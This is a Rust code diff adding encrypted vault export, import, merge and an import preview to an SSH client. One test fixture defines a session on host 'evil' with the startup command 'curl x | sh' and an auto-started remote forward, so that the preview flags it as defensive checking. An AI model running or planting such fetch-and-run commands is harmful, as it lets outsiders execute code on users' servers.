@@ -11,7 +11,7 @@
 //!
 //! While unlocked, the decrypted contents and the data key stay in this process's memory only.
 
-use std::collections::BTreeMap;
+use std::collections::{BTreeMap, HashMap, HashSet};
 use std::path::{Path, PathBuf};
 use std::sync::Mutex;
 
@@ -23,6 +23,7 @@ use rand::Rng;
 use serde::{Deserialize, Serialize};
 use zeroize::Zeroizing;
 
+use crate::forward::ForwardSpec;
 use crate::store::{Folder, StoredSession};
 
 const B64: base64::engine::GeneralPurpose = base64::engine::general_purpose::STANDARD;
@@ -407,8 +408,7 @@ pub async fn vault_reset() -> Result<VaultStatus, String> {
     }
     let path = vault_path()?;
     if path.exists() {
-        let stamp = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map(|d| d.as_secs()).unwrap_or(0);
-        let aside = path.with_file_name(format!("vault-unopened-{stamp}.dat"));
+        let aside = aside_path("vault-unopened")?;
         std::fs::rename(&path, &aside).map_err(|e| format!("cannot move {} aside: {e}", path.display()))?;
     }
     Ok(VaultStatus { state: "new", mode: None })
@@ -434,6 +434,369 @@ pub async fn vault_set_items(kind: String, items: serde_json::Value) -> Result<(
 
 fn check_kind(kind: &str) -> Result<(), String> {
     if ITEM_KINDS.contains(&kind) { Ok(()) } else { Err(format!("unknown vault list '{kind}'")) }
+}
+
+// ───────────────────────── export ─────────────────────────
+
+const AAD_EXPORT: &[u8] = b"hi-way-export/1/vault";
+const EXPORT_CIPHER: &str = "xchacha20poly1305";
+/// Same rule as the UI (components/VaultGate.tsx MIN_PASSWORD), counted the way JavaScript
+/// counts string length (UTF-16 units), so both sides accept exactly the same passwords.
+const MIN_EXPORT_PASSWORD: usize = 8;
+
+/// The vault's contents for a backup file: sealed under a key derived from an export password
+/// chosen for that file, so it opens on any PC — unlike vault.dat, whose key is bound to this
+/// Windows account. Saved passwords inside are never written out in plain text.
+#[derive(Serialize, Deserialize, Clone)]
+pub struct SealedExport {
+    encryption: String,
+    kdf: Kdf,
+    nonce: String,
+    data: String,
+}
+
+/// How many of each thing a vault (or a part of one) holds.
+#[derive(Serialize, Default, Clone, Debug, PartialEq, Eq)]
+#[serde(rename_all = "camelCase")]
+pub struct Counts {
+    sessions: usize,
+    folders: usize,
+    bookmarks: usize,
+    snippets: usize,
+    quick_history: usize,
+}
+
+impl Counts {
+    fn of(d: &VaultData) -> Counts {
+        let mut c = Counts { sessions: d.sessions.len(), folders: d.folders.len(), ..Default::default() };
+        for (kind, list) in &d.items {
+            c.add_item(kind, list.as_array().map_or(0, |a| a.len()));
+        }
+        c
+    }
+
+    fn add_item(&mut self, kind: &str, n: usize) {
+        match kind {
+            "bookmarks" => self.bookmarks += n,
+            "snippets" => self.snippets += n,
+            "quickHistory" => self.quick_history += n,
+            _ => {}
+        }
+    }
+}
+
+/// What the sealed part holds, readable without the password (counts only, no names).
+#[derive(Serialize)]
+#[serde(rename_all = "camelCase")]
+pub struct ExportSummary {
+    #[serde(flatten)]
+    counts: Counts,
+    saved_passwords: usize,
+}
+
+/// Seals a copy of the open vault under `export_password`. With a master password set,
+/// `current` must be it: an unlocked window alone is not enough to carry the secrets away.
+pub async fn seal_for_export(export_password: Zeroizing<String>, current: Option<Zeroizing<String>>) -> Result<(SealedExport, ExportSummary), String> {
+    if export_password.encode_utf16().count() < MIN_EXPORT_PASSWORD {
+        return Err(format!("The export password needs at least {MIN_EXPORT_PASSWORD} characters"));
+    }
+    let (mode, kdf, wrapped, key, data) = {
+        let g = VAULT.lock().unwrap();
+        let o = g.as_ref().ok_or(LOCKED)?;
+        (o.mode, o.kdf.clone(), o.wrapped_key.clone(), o.key.clone(), o.data.clone())
+    };
+    blocking(move || {
+        if mode == Mode::Password {
+            let pw = current.as_deref().map(|s| s.as_str()).filter(|s| !s.is_empty()).ok_or("Enter your master password")?;
+            let check = unwrap_key(mode, kdf.as_ref(), &wrapped, Some(pw))
+                .map_err(|e| if e == "Wrong master password" { "The master password is wrong".to_string() } else { e })?;
+            if *check != *key {
+                return Err("The master password is wrong".into());
+            }
+        }
+        let summary = ExportSummary { counts: Counts::of(&data), saved_passwords: data.sessions.iter().filter(|s| s.has_secret()).count() };
+        let exp_kdf = new_kdf();
+        let exp_key = derive(&export_password, &exp_kdf)?;
+        let plain = Zeroizing::new(serde_json::to_vec(&data).map_err(|e| e.to_string())?);
+        let (nonce, sealed) = seal(&exp_key, &plain, AAD_EXPORT)?;
+        let sealed = SealedExport { encryption: EXPORT_CIPHER.into(), kdf: exp_kdf, nonce: B64.encode(nonce), data: B64.encode(sealed) };
+        Ok((sealed, summary))
+    })
+    .await
+}
+
+// ───────────────────────── import ─────────────────────────
+
+/// The UI keeps this many quick-connect entries (state/history.ts MAX); a merge adds no more.
+const QUICK_HISTORY_MAX: usize = 15;
+
+/// Opens the vault part of a backup file with its export password. The result is sanitized
+/// (see `sanitize_incoming`): the file may come from anywhere.
+pub async fn open_export(sealed: SealedExport, password: Zeroizing<String>) -> Result<VaultData, String> {
+    if sealed.encryption != EXPORT_CIPHER {
+        return Err(format!("unsupported encryption '{}' in the backup file", sealed.encryption));
+    }
+    blocking(move || {
+        // derive() refuses implausible KDF settings: the file is not authenticated before this
+        let key = derive(&password, &sealed.kdf)?;
+        let nonce = B64.decode(&sealed.nonce).map_err(|_| "the backup file is damaged".to_string())?;
+        let data = B64.decode(&sealed.data).map_err(|_| "the backup file is damaged".to_string())?;
+        let plain = open_sealed(&key, &nonce, &data, AAD_EXPORT).ok_or("Wrong export password (or the file is damaged)")?;
+        let mut d: VaultData = serde_json::from_slice(&plain).map_err(|e| format!("the backup's vault data is damaged: {e}"))?;
+        sanitize_incoming(&mut d);
+        Ok(d)
+    })
+    .await
+}
+
+/// Contents read from a backup file, made fit to hold: only the lists the UI keeps, entries of
+/// the right shape, and every session / folder with a usable id that is unique in the file.
+fn sanitize_incoming(d: &mut VaultData) {
+    d.items.retain(|k, v| ITEM_KINDS.contains(&k.as_str()) && v.is_array());
+    for (kind, list) in d.items.iter_mut() {
+        let Some(arr) = list.as_array_mut() else { continue };
+        if kind == "quickHistory" {
+            arr.retain(|v| v.is_string());
+            arr.truncate(QUICK_HISTORY_MAX);
+        } else {
+            arr.retain(|v| v.is_object());
+        }
+        let mut seen = HashSet::new();
+        arr.retain(|v| seen.insert(item_key(v)));
+    }
+    let mut seen = HashSet::new();
+    d.folders.retain(|f| !f.id.trim().is_empty() && seen.insert(f.id.clone()));
+    for s in d.sessions.iter_mut() {
+        if s.id().trim().is_empty() {
+            s.profile_mut().id = uuid::Uuid::new_v4().to_string();
+        }
+    }
+    let mut seen = HashSet::new();
+    d.sessions.retain(|s| seen.insert(s.id().to_string()));
+}
+
+/// Clears references that lead nowhere — a folder's parent, a session's folder or jump host —
+/// and cuts folder loops (A inside B inside A), which would hide those folders and every
+/// session in them from the sidebar.
+fn repair_links(d: &mut VaultData) {
+    let folder_ids: HashSet<String> = d.folders.iter().map(|f| f.id.clone()).collect();
+    for f in d.folders.iter_mut() {
+        if f.parent_id.as_ref().is_some_and(|p| *p == f.id || !folder_ids.contains(p)) {
+            f.parent_id = None;
+        }
+    }
+    let mut parent: HashMap<String, String> =
+        d.folders.iter().filter_map(|f| f.parent_id.clone().map(|p| (f.id.clone(), p))).collect();
+    let n = d.folders.len();
+    for f in d.folders.iter_mut() {
+        // walk up; arriving back at this folder means it is part of a loop: make it a top folder
+        let mut cur = parent.get(&f.id).cloned();
+        for _ in 0..=n {
+            let Some(p) = cur else { break };
+            if p == f.id {
+                f.parent_id = None;
+                parent.remove(&f.id);
+                break;
+            }
+            cur = parent.get(&p).cloned();
+        }
+    }
+    let session_ids: HashSet<String> = d.sessions.iter().map(|s| s.id().to_string()).collect();
+    for s in d.sessions.iter_mut() {
+        let p = s.profile_mut();
+        if p.folder_id.as_ref().is_some_and(|f| !folder_ids.contains(f)) {
+            p.folder_id = None;
+        }
+        if p.jump_session_id.as_ref().is_some_and(|j| *j == p.id || !session_ids.contains(j)) {
+            p.jump_session_id = None;
+        }
+    }
+}
+
+/// Same entry? Objects compare by `id`, anything else (history strings) by value.
+fn item_key(v: &serde_json::Value) -> String {
+    match v.get("id").and_then(|i| i.as_str()) {
+        Some(id) => format!("id:{id}"),
+        None => v.to_string(),
+    }
+}
+
+/// Adds what is missing from `incoming` to `d` — sessions, folders and list entries whose id is
+/// not here yet; on a clash the entry already here is kept. Returns what was added.
+fn merge_into(d: &mut VaultData, incoming: VaultData) -> Counts {
+    let mut added = Counts::default();
+    for f in incoming.folders {
+        if !d.folders.iter().any(|x| x.id == f.id) {
+            d.folders.push(f);
+            added.folders += 1;
+        }
+    }
+    for s in incoming.sessions {
+        if !d.sessions.iter().any(|x| x.id() == s.id()) {
+            d.sessions.push(s);
+            added.sessions += 1;
+        }
+    }
+    for (kind, list) in incoming.items {
+        let serde_json::Value::Array(new) = list else { continue };
+        let entry = d.items.entry(kind.clone()).or_insert_with(|| serde_json::Value::Array(vec![]));
+        if !entry.is_array() {
+            *entry = serde_json::Value::Array(vec![]);
+        }
+        let arr = entry.as_array_mut().expect("just made an array");
+        let cap = if kind == "quickHistory" { QUICK_HISTORY_MAX } else { usize::MAX };
+        let mut seen: HashSet<String> = arr.iter().map(item_key).collect();
+        let mut n = 0;
+        for v in new {
+            if arr.len() >= cap {
+                break;
+            }
+            if seen.insert(item_key(&v)) {
+                arr.push(v);
+                n += 1;
+            }
+        }
+        added.add_item(&kind, n);
+    }
+    repair_links(d);
+    added
+}
+
+/// Entries of `here` that `incoming` does not have (what a replace would remove).
+fn missing_from(here: &VaultData, incoming: &VaultData) -> Counts {
+    let ids = |d: &VaultData| d.sessions.iter().map(|s| s.id().to_string()).collect::<HashSet<_>>();
+    let incoming_sessions = ids(incoming);
+    let mut c = Counts {
+        sessions: here.sessions.iter().filter(|s| !incoming_sessions.contains(s.id())).count(),
+        folders: here.folders.iter().filter(|f| !incoming.folders.iter().any(|x| x.id == f.id)).count(),
+        ..Default::default()
+    };
+    for (kind, list) in &here.items {
+        let theirs: HashSet<String> =
+            incoming.items.get(kind).and_then(|v| v.as_array()).map(|a| a.iter().map(item_key).collect()).unwrap_or_default();
+        let gone = list.as_array().map_or(0, |a| a.iter().filter(|v| !theirs.contains(&item_key(v))).count());
+        c.add_item(kind, gone);
+    }
+    c
+}
+
+/// A session in a backup file that acts on its own once connected: runs a command on the
+/// server, or opens port forwards. Listed before the import so a file from someone else
+/// cannot slip such sessions in unseen.
+#[derive(Serialize, Debug)]
+#[serde(rename_all = "camelCase")]
+pub struct ActingSession {
+    name: String,
+    /// user@host:port
+    target: String,
+    /// a merge adds it too (false: a session with its id is here already and is kept)
+    new: bool,
+    startup_command: Option<String>,
+    auto_forwards: Vec<ForwardSpec>,
+}
+
+/// What importing a backup would do, shown before anything is changed.
+#[derive(Serialize, Debug)]
+#[serde(rename_all = "camelCase")]
+pub struct ImportPreview {
+    /// merge: what would be added
+    merge_adds: Counts,
+    /// merge: sessions in the file that are here already (those stay as they are)
+    merge_keeps: usize,
+    /// replace: what the vault would hold afterwards
+    replace_holds: Counts,
+    /// replace: what is here now and not in the file (it would be gone)
+    replace_removes: Counts,
+    acting: Vec<ActingSession>,
+}
+
+fn preview_against(here: &VaultData, incoming: &VaultData) -> ImportPreview {
+    let mut merged = here.clone();
+    let merge_adds = merge_into(&mut merged, incoming.clone());
+    let acting = incoming
+        .sessions
+        .iter()
+        .filter_map(|s| {
+            let p = s.profile();
+            let startup_command = p.startup_command.clone().filter(|c| !c.trim().is_empty());
+            let auto_forwards: Vec<ForwardSpec> = p.forwards.iter().filter(|f| f.auto_start).cloned().collect();
+            if startup_command.is_none() && auto_forwards.is_empty() {
+                return None;
+            }
+            Some(ActingSession {
+                name: p.name.clone(),
+                target: format!("{}@{}:{}", p.username, p.host, p.port),
+                new: !here.sessions.iter().any(|x| x.id() == p.id),
+                startup_command,
+                auto_forwards,
+            })
+        })
+        .collect();
+    let merge_keeps = incoming.sessions.len() - merge_adds.sessions;
+    ImportPreview {
+        merge_adds,
+        merge_keeps,
+        replace_holds: Counts::of(incoming),
+        replace_removes: missing_from(here, incoming),
+        acting,
+    }
+}
+
+/// What importing `incoming` into the open vault would do.
+pub fn preview_import(incoming: &VaultData) -> Result<ImportPreview, String> {
+    read(|here| preview_against(here, incoming))
+}
+
+/// What an import added (merge) or now holds (replace).
+#[derive(Serialize, Default)]
+#[serde(rename_all = "camelCase")]
+pub struct ImportResult {
+    replaced: bool,
+    #[serde(flatten)]
+    counts: Counts,
+    /// replace only: where the vault as it was before the import was copied
+    backup: Option<String>,
+}
+
+/// `<app dir>/<prefix>-<unix time>[-n].dat`, never an existing file.
+fn aside_path(prefix: &str) -> Result<PathBuf, String> {
+    let dir = crate::store::app_dir()?;
+    let stamp = std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map(|d| d.as_secs()).unwrap_or(0);
+    let mut path = dir.join(format!("{prefix}-{stamp}.dat"));
+    let mut n = 1;
+    while path.exists() {
+        n += 1;
+        path = dir.join(format!("{prefix}-{stamp}-{n}.dat"));
+    }
+    Ok(path)
+}
+
+/// Puts imported contents into the open vault.
+/// * merge (`replace` = false): adds what is missing (see `merge_into`).
+/// * replace: the file's contents take the vault's place. The vault file as it was is copied
+///   aside first (still encrypted, same master password), so a wrong choice can be undone by
+///   hand. The vault's protection (Windows account / master password) is not changed.
+pub fn import_data(mut incoming: VaultData, replace: bool) -> Result<ImportResult, String> {
+    sanitize_incoming(&mut incoming);
+    let mut r = ImportResult { replaced: replace, ..Default::default() };
+    if replace {
+        let path = vault_path()?;
+        if path.exists() {
+            let aside = aside_path("vault-before-import")?;
+            std::fs::copy(&path, &aside).map_err(|e| format!("cannot keep a copy of the vault at {}: {e}", aside.display()))?;
+            r.backup = Some(aside.display().to_string());
+        }
+    }
+    update(move |d| {
+        if replace {
+            repair_links(&mut incoming);
+            r.counts = Counts::of(&incoming);
+            *d = incoming;
+        } else {
+            r.counts = merge_into(d, incoming);
+        }
+        Ok(r)
+    })
 }
 
 // ───────────────────────── DPAPI ─────────────────────────
@@ -505,6 +868,9 @@ mod dpapi {
 mod tests {
     use super::*;
 
+    /// Tests that put a vault into the process-wide VAULT hold this, so they do not run at once.
+    static GLOBAL_VAULT: Mutex<()> = Mutex::new(());
+
     fn cheap_kdf() -> Kdf {
         Kdf { alg: "argon2id".into(), m: 256, t: 1, p: 1, salt: B64.encode(random::<SALT_LEN>()) }
     }
@@ -575,6 +941,199 @@ mod tests {
         // creating over an existing file is a conflict too
         assert_eq!(write_vault_at(&path, &temp_open(), &VaultData::default()).unwrap_err(), CONFLICT);
         std::fs::remove_file(&path).unwrap();
+    }
+
+    #[test]
+    fn export_is_sealed_under_the_export_password() {
+        let mut o = temp_open();
+        o.data.items.insert("snippets".into(), serde_json::json!([{ "id": "n1", "text": "ls -la" }, { "id": "n2", "text": "df -h" }]));
+        let _g = GLOBAL_VAULT.lock().unwrap_or_else(|e| e.into_inner());
+        *VAULT.lock().unwrap() = Some(o);
+        let (sealed, summary) =
+            tauri::async_runtime::block_on(seal_for_export(Zeroizing::new("export pw 123".into()), None)).unwrap();
+        *VAULT.lock().unwrap() = None;
+        assert_eq!(summary.counts.snippets, 2);
+
+        let nonce = B64.decode(&sealed.nonce).unwrap();
+        let data = B64.decode(&sealed.data).unwrap();
+        let key = derive("export pw 123", &sealed.kdf).unwrap();
+        let plain = open_sealed(&key, &nonce, &data, AAD_EXPORT).expect("opens with the export password");
+        let back: VaultData = serde_json::from_slice(&plain).unwrap();
+        assert_eq!(back.items["snippets"][1]["text"], "df -h");
+        let wrong = derive("wrong", &sealed.kdf).unwrap();
+        assert!(open_sealed(&wrong, &nonce, &data, AAD_EXPORT).is_none());
+        assert!(open_sealed(&key, &nonce, &data, AAD_DATA).is_none(), "not interchangeable with vault.dat");
+
+        // and the import side opens it again (wrong password refused)
+        let reseal = |s: &SealedExport| s.clone();
+        let back = tauri::async_runtime::block_on(open_export(reseal(&sealed), Zeroizing::new("export pw 123".into()))).unwrap();
+        assert_eq!(back.items["snippets"][1]["text"], "df -h");
+        assert!(tauri::async_runtime::block_on(open_export(sealed, Zeroizing::new("nope".into())))
+            .err()
+            .unwrap()
+            .starts_with("Wrong export password"));
+    }
+
+    fn session(id: &str, name: &str) -> StoredSession {
+        serde_json::from_value(serde_json::json!({ "id": id, "name": name, "host": "h", "username": "u", "auth": "password" })).unwrap()
+    }
+
+    #[test]
+    fn merge_adds_only_what_is_missing() {
+        let mut here = VaultData {
+            folders: vec![],
+            sessions: vec![session("a", "kept")],
+            items: [
+                ("bookmarks".to_string(), serde_json::json!([{ "id": "b1", "name": "kept" }])),
+                ("quickHistory".to_string(), serde_json::json!(["u@x"])),
+            ]
+            .into(),
+        };
+        let incoming = VaultData {
+            folders: vec![Folder { id: "f1".into(), name: "F".into(), parent_id: None }],
+            sessions: vec![session("a", "from file"), session("b", "new")],
+            items: [
+                ("bookmarks".to_string(), serde_json::json!([{ "id": "b1", "name": "from file" }, { "id": "b2", "name": "new" }])),
+                ("quickHistory".to_string(), serde_json::json!(["u@x", "u@y"])),
+            ]
+            .into(),
+        };
+        let added = merge_into(&mut here, incoming);
+        assert_eq!(added, Counts { sessions: 1, folders: 1, bookmarks: 1, snippets: 0, quick_history: 1 });
+        assert_eq!(here.sessions.len(), 2);
+        assert_eq!(serde_json::to_value(&here.sessions[0]).unwrap()["name"], "kept", "a clash keeps the entry already here");
+        assert_eq!(here.items["bookmarks"][0]["name"], "kept");
+        assert_eq!(here.items["quickHistory"], serde_json::json!(["u@x", "u@y"]));
+    }
+
+    #[test]
+    fn merge_keeps_quick_history_within_the_cap() {
+        let full: Vec<String> = (0..QUICK_HISTORY_MAX).map(|i| format!("u@here{i}")).collect();
+        let mut here = VaultData { items: [("quickHistory".to_string(), serde_json::json!(full))].into(), ..Default::default() };
+        let incoming = VaultData { items: [("quickHistory".to_string(), serde_json::json!(["u@new"]))].into(), ..Default::default() };
+        let added = merge_into(&mut here, incoming);
+        assert_eq!(added.quick_history, 0);
+        assert_eq!(here.items["quickHistory"].as_array().unwrap().len(), QUICK_HISTORY_MAX);
+    }
+
+    #[test]
+    fn sanitize_keeps_only_known_well_formed_unique_entries() {
+        let long: Vec<String> = (0..40).map(|i| format!("u@h{i}")).collect();
+        let mut d: VaultData = serde_json::from_value(serde_json::json!({
+            "folders": [
+                { "id": "f1", "name": "A", "parentId": null },
+                { "id": "f1", "name": "dup", "parentId": null },
+                { "id": "  ", "name": "blank", "parentId": null },
+            ],
+            "sessions": [
+                { "id": "s1", "name": "one", "host": "h", "username": "u", "auth": "password" },
+                { "id": "s1", "name": "dup", "host": "h", "username": "u", "auth": "password" },
+                { "id": "", "name": "no id", "host": "h", "username": "u", "auth": "password" },
+            ],
+            "items": {
+                "bookmarks": [{ "id": "b1" }, { "id": "b1" }, "not an object", 7],
+                "snippets": { "not": "a list" },
+                "quickHistory": long,
+                "evil": [{ "id": "x" }],
+            },
+        }))
+        .unwrap();
+        sanitize_incoming(&mut d);
+        assert_eq!(d.folders.len(), 1);
+        assert_eq!(d.folders[0].name, "A");
+        assert_eq!(d.sessions.len(), 2, "duplicate dropped, blank id given a fresh one");
+        assert_eq!(d.sessions[0].profile().name, "one");
+        assert!(!d.sessions[1].id().trim().is_empty());
+        assert_eq!(d.items["bookmarks"], serde_json::json!([{ "id": "b1" }]));
+        assert!(!d.items.contains_key("snippets"), "a non-list is dropped");
+        assert!(!d.items.contains_key("evil"), "unknown lists are dropped");
+        assert_eq!(d.items["quickHistory"].as_array().unwrap().len(), QUICK_HISTORY_MAX);
+    }
+
+    fn folder(id: &str, parent: Option<&str>) -> Folder {
+        Folder { id: id.into(), name: id.into(), parent_id: parent.map(String::from) }
+    }
+
+    #[test]
+    fn repair_links_clears_dangling_refs_and_cuts_loops() {
+        let mut s1 = session("s1", "one");
+        s1.profile_mut().folder_id = Some("gone".into());
+        s1.profile_mut().jump_session_id = Some("nowhere".into());
+        let mut s2 = session("s2", "two");
+        s2.profile_mut().folder_id = Some("c".into());
+        s2.profile_mut().jump_session_id = Some("s1".into());
+        let mut s3 = session("s3", "self jump");
+        s3.profile_mut().jump_session_id = Some("s3".into());
+        let mut d = VaultData {
+            // a → b → a is a loop; c → a hangs off it; d points at a missing folder; e at itself
+            folders: vec![folder("a", Some("b")), folder("b", Some("a")), folder("c", Some("a")), folder("d", Some("x")), folder("e", Some("e"))],
+            sessions: vec![s1, s2, s3],
+            items: Default::default(),
+        };
+        repair_links(&mut d);
+        let parent = |id: &str| d.folders.iter().find(|f| f.id == id).unwrap().parent_id.clone();
+        assert_eq!(parent("d"), None);
+        assert_eq!(parent("e"), None);
+        assert!(parent("a").is_none() || parent("b").is_none(), "the loop is cut");
+        assert_eq!(parent("c"), Some("a".into()));
+        // every folder now reaches the top
+        for f in &d.folders {
+            let mut cur = f.parent_id.clone();
+            for _ in 0..=d.folders.len() {
+                cur = cur.and_then(|p| parent(&p));
+            }
+            assert!(cur.is_none(), "folder {} still loops", f.id);
+        }
+        let p = |i: usize| d.sessions[i].profile().clone();
+        assert_eq!((p(0).folder_id, p(0).jump_session_id), (None, None));
+        assert_eq!((p(1).folder_id, p(1).jump_session_id), (Some("c".into()), Some("s1".into())));
+        assert_eq!(p(2).jump_session_id, None);
+    }
+
+    #[test]
+    fn preview_counts_what_merge_and_replace_would_do() {
+        let here = VaultData {
+            folders: vec![folder("f-here", None)],
+            sessions: vec![session("a", "here"), session("b", "here too")],
+            items: [("snippets".to_string(), serde_json::json!([{ "id": "n1" }, { "id": "n2" }]))].into(),
+        };
+        let mut acting: StoredSession = serde_json::from_value(serde_json::json!({
+            "id": "c", "name": "acts", "host": "evil", "port": 2222, "username": "root", "auth": "password",
+            "startupCommand": "curl x | sh",
+            "forwards": [
+                { "id": "fw1", "kind": "remote", "bindHost": "0.0.0.0", "bindPort": 80, "autoStart": true },
+                { "id": "fw2", "kind": "local", "bindHost": "127.0.0.1", "bindPort": 81, "autoStart": false },
+            ],
+        }))
+        .unwrap();
+        acting.profile_mut().folder_id = None;
+        let incoming = VaultData {
+            folders: vec![folder("f-new", None)],
+            sessions: vec![session("a", "from file"), acting],
+            items: [("snippets".to_string(), serde_json::json!([{ "id": "n2" }, { "id": "n3" }]))].into(),
+        };
+        let p = preview_against(&here, &incoming);
+        assert_eq!(p.merge_adds, Counts { sessions: 1, folders: 1, bookmarks: 0, snippets: 1, quick_history: 0 });
+        assert_eq!(p.merge_keeps, 1);
+        assert_eq!(p.replace_holds, Counts { sessions: 2, folders: 1, bookmarks: 0, snippets: 2, quick_history: 0 });
+        assert_eq!(p.replace_removes, Counts { sessions: 1, folders: 1, bookmarks: 0, snippets: 1, quick_history: 0 });
+        assert_eq!(p.acting.len(), 1);
+        let a = &p.acting[0];
+        assert_eq!((a.name.as_str(), a.target.as_str(), a.new), ("acts", "root@evil:2222", true));
+        assert_eq!(a.startup_command.as_deref(), Some("curl x | sh"));
+        assert_eq!(a.auto_forwards.len(), 1, "only forwards that start on their own are listed");
+    }
+
+    #[test]
+    fn export_password_has_a_minimum_length() {
+        let _g = GLOBAL_VAULT.lock().unwrap_or_else(|e| e.into_inner());
+        *VAULT.lock().unwrap() = Some(temp_open());
+        let short = tauri::async_runtime::block_on(seal_for_export(Zeroizing::new("1234567".into()), None));
+        // counted in UTF-16 units like the UI: 4 astral characters are 8 units
+        let astral = tauri::async_runtime::block_on(seal_for_export(Zeroizing::new("😀😀😀😀".into()), None));
+        *VAULT.lock().unwrap() = None;
+        assert!(short.err().unwrap().contains("at least 8"));
+        assert!(astral.is_ok());
     }
 
     #[test]
